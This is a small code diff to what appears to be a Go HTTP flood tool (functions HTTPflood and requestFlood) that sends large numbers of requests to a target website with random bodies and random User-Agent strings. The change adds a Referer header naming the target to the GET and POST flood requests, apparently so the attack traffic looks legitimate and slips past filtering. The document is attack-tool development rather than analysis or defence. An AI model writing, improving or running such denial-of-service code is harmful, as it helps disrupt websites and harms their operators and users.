@@ -18,6 +18,7 @@ func HTTPflood(website string, reqMethod string, numRequests int, size int) {
 
 	// Generate a random request body with the specified size
 	body := generateRandomBody(size)
+
 	// create a goroutine for each request
 
 	// divide numrequests by four
@@ -48,6 +49,7 @@ func requestFlood(reqMethod string, website string, body *bytes.Buffer) {
 			return
 		}
 		req.Header.Set("User-Agent", uarand.GetRandom())
+		req.Header.Set("Referer", website)
 
 		resp, err := client.Do(req)
 		if err != nil {
@@ -65,6 +67,7 @@ func requestFlood(reqMethod string, website string, body *bytes.Buffer) {
 		//resp, err = http.Post(website, "application/x-www-form-urlencoded", body)
 		req.Header.Set("Content-Type", "application/x-www-form-urlencoded")
 		req.Header.Set("User-Agent", uarand.GetRandom())
+		req.Header.Set("Referer", website)
 
 		resp, err := client.Do(req)
 		if err != nil {
